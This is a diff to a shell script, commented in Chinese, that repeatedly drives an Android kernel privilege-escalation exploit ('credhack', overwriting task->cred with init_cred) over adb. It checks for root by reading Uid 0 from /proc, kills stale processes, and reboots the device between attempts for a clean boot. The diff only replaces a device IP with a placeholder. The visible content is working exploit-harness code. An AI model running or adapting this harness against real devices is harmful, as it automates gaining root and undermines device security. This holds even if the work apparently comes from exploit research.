@@ -2,7 +2,7 @@
 # A611: 常驻刷 credhack 样本（task->cred = init_cred）
 #   判据：/proc/<pid>/status 的 Uid 出现 0 0 0 0（走 real_cred）或 ev 出现 47530000
 cd "$(dirname "$0")/../.." || exit 1
-MAX=${1:-200}; DEV=192.168.31.142:5555
+MAX=${1:-200}; DEV=<dev>:5555
 MINUP=${MINUP:-70}   # ★A611b: 三星经验——开机 <120s 时写窗口关闭(ret=0)，必须等够 boot quiet window
 BIN=tmp/root/bin/glf.p177; EXP=bc4a1b9f7c76e273ec3087e3ffec1d11
 LOG=tmp/root/credhack_attempts.log
@@ -49,7 +49,7 @@ for A in $(seq 1 $MAX); do
   timeout 10 adb -s $DEV shell 'killall -9 glfZ 2>/dev/null' >/dev/null 2>&1
   # ★A623: 公开实现实测"连续 panic 后命中率显著下降(churn)"，一次开机只试一次；
   # 本轮结束后主动重启，拿一个干净 boot 再试。
-  if ping -c1 -W2 192.168.31.142 >/dev/null 2>&1; then
+  if ping -c1 -W2 <dev> >/dev/null 2>&1; then
     echo "reboot-for-clean-boot" >> $LOG
     timeout 20 adb -s $DEV reboot >/dev/null 2>&1
     sleep 20
